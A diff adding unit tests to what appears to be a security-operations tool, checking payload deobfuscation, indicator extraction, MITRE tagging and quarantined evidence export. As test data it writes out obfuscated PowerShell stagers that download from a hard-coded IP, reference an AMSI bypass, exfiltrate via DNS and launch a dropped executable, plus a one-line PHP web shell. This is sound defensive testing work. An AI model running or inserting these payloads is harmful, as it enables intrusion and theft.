@@ -204,9 +204,65 @@ class TestGuardianSoc(unittest.TestCase):
                 with urllib.request.urlopen(get_req, timeout=5) as resp3:
                     inc_data = json.loads(resp3.read().decode("utf-8"))
                 self.assertEqual(inc_data["incident"]["mitre_id"], "T1486")
+
+                # 6. POST /api/intel/analyze-payload decodes obfuscated stager via API
+                ap_req = urllib.request.Request(
+                    f"{base}/api/intel/analyze-payload",
+                    data=json.dumps(
+                        {
+                            "payload": """powershell -NoP -Command "$u='ht'+'tp://84.200.89.62/p/'+'client_'+'poly.exe'; $a='Amsi'+'Utils'; nslookup racestart.elosrce.zmim.cc 84.200.89.62" """
+                        }
+                    ).encode("utf-8"),
+                    headers={"Content-Type": "application/json", "Cookie": cookie_hdr, "X-CSRF-Token": csrf},
+                    method="POST",
+                )
+                with urllib.request.urlopen(ap_req, timeout=5) as resp4:
+                    ap_data = json.loads(resp4.read().decode("utf-8"))
+                self.assertTrue(ap_data["ok"])
+                self.assertTrue(ap_data["analysis"]["was_obfuscated"])
+                self.assertEqual(ap_data["analysis"]["urls"][0]["filename"], "client_poly.exe")
             finally:
                 srv.shutdown()
                 srv.server_close()
+
+    def test_payload_deobfuscation_ioc_extraction_and_safe_evidence_zip(self) -> None:
+        # 1. Complex real-world obfuscated PowerShell in-memory shellcode + AMSI + DNS exfil payload
+        real_ps = (
+            """/c powershell -NoP -Command "try{ $t='System.Net.' + 'Web' + 'Client'; """
+            """$u='ht' + 'tp://84.200.89.62/p/kx2.cs'; $mn='Down' + 'load' + 'String'; """
+            """Add-Type -TypeDefinition $src; $v='ht' + 'tp://84.200.89.62/p/sc.bin'; """
+            """$mn2='Down'+'load'+'Data'; nslookup ('scb' + $b.Length + '.elosrce.zmim.cc') 84.200.89.62; """
+            """$a='Amsi'+'Utils'; $p='C:\\Windows\\Temp\\' + 'client_' + 'poly.exe'; """
+            """[System.Diagnostics.Process]::Start($p); Start-Sleep -Seconds 3600 }" """
+        )
+        res = soc_engine.analyze_payload_forensics(real_ps, store=None, allow_geo_network=False)
+        self.assertTrue(res["was_obfuscated"])
+        url_files = {u["filename"] for u in res["urls"]}
+        self.assertIn("kx2.cs", url_files)
+        self.assertIn("sc.bin", url_files)
+        self.assertTrue(any("hxxp://84[.]200[.]89[.]62/p/kx2[.]cs" == u["defanged"] for u in res["urls"]))
+        self.assertTrue(any(i["ip"] == "84.200.89.62" for i in res["ips"]))
+        self.assertTrue(any(d["domain"] == "elosrce.zmim.cc" for d in res["domains"]))
+        self.assertTrue(any("client_poly.exe" in p for p in res["dropped_paths"]))
+        mitres = {s["mitre_id"] for s in res["intent_steps"]}
+        for expected in ("T1027", "T1562.001", "T1105", "T1620", "T1059", "T1071.004", "T1497"):
+            self.assertIn(expected, mitres, f"Missing expected MITRE {expected}")
+
+        # 2. Safe password-protected evidence ZIP keeps server copy locked chmod 000!
+        with tempfile.TemporaryDirectory() as tmpdir:
+            qfile = Path(tmpdir) / "shell.php.quarantined"
+            qfile.write_bytes(b"<?php system($_GET['cmd']); ?>")
+            qfile.chmod(0o000)
+            try:
+                zbytes, zname = soc_engine.build_safe_evidence_zip(
+                    qfile, "/var/www/shell.php", {"reason": "test webshell"}
+                )
+                self.assertTrue(zname.endswith(".zip"))
+                self.assertTrue(zbytes.startswith(b"PK"))
+                # Server file MUST remain chmod 000 after export!
+                self.assertEqual(qfile.stat().st_mode & 0o777, 0o000)
+            finally:
+                qfile.chmod(0o600)
 
 
 if __name__ == "__main__":
